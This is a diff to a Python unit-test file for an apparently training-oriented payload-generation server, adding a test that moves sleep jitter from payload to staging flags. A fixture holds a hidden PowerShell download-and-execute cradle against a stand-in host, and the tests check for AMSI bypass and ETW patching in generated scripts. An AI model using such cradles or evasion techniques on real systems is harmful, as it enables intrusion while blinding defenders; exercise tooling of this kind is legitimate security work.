@@ -420,8 +420,8 @@ class FacilitatorTests(unittest.TestCase):
                     state._payload_flags = saved_pf
                     state._staging_flags = saved_sf
 
-    def test_payload_amsi_etw_adds_jitter_and_etw(self):
-        """POST /api/payload amsi+etw=true adds jitter and ETW patch."""
+    def test_payload_amsi_etw_adds_etw_without_jitter(self):
+        """POST /api/payload amsi+etw=true adds ETW patch but NOT jitter (jitter is now a staging flag)."""
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             script_dir = root / 'rmm' / 'alpha'
@@ -446,10 +446,53 @@ class FacilitatorTests(unittest.TestCase):
                         data = json.load(response)
                     self.assertTrue(data['ok'])
                     result = (script_dir / 'install.ps1').read_text()
-                    self.assertIn('Start-Sleep', result)
+                    self.assertNotIn('Start-Sleep', result)
                     self.assertIn('PSEtwLogProvider', result)
                     self.assertIn('msiInit', result)
                     self.assertIn('$Tool = "alpha"', result)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    state._payload_flags = saved_pf
+                    state._staging_flags = saved_sf
+
+    def test_staging_jitter_adds_sleep(self):
+        """POST /api/staging jitter=true adds Start-Sleep to stage0."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            index_html = (
+                '<script>\n'
+                'let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://test.example.com/ttx/stage1.ps1 -useb | iex"`;\n'
+                '</script>\n'
+            )
+            (root / 'index.html').write_text(index_html)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            (script_dir / 'install.ps1').write_text('$Tool = "alpha"\n')
+            saved_pf = dict(state._payload_flags)
+            saved_sf = dict(state._staging_flags)
+            with patch.object(state, 'ROOT', root), \
+                 patch.object(state, '_difficulty', 'normal'):
+                state._payload_flags = {k: False for k in state._payload_flags}
+                state._staging_flags = {k: False for k in state._staging_flags}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base = f'http://127.0.0.1:{httpd.server_port}'
+                    body = json.dumps({'flags': {'jitter': True}}).encode()
+                    req = Request(base + '/api/staging', data=body,
+                                  headers={'Content-Type': 'application/json'})
+                    with urlopen(req) as response:
+                        data = json.load(response)
+                    self.assertTrue(data['ok'])
+                    self.assertTrue(data['flags']['jitter'])
+                    html = (root / 'index.html').read_text()
+                    self.assertIn('stage0.ps1', html)
+                    stage0 = (root / 'stage0.ps1').read_text()
+                    self.assertIn('Start-Sleep', stage0)
+                    self.assertIn('Get-Random', stage0)
+                    self.assertNotIn('PSEtwLogProvider', stage0)
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
@@ -1064,8 +1107,9 @@ class FacilitatorTests(unittest.TestCase):
                         ({'amsi': True}, {}),
                         ({'etw': True}, {}),
                         ({}, {'cradle': True}),
+                        ({}, {'jitter': True}),
                         ({'strings': True}, {}),
-                        ({'amsi': True, 'etw': True, 'strings': True}, {'cradle': True}),
+                        ({'amsi': True, 'etw': True, 'strings': True}, {'cradle': True, 'jitter': True}),
                     ]
                     for payload_flags, staging_flags in combos:
                         full_pf = {k: False for k in state._payload_flags}
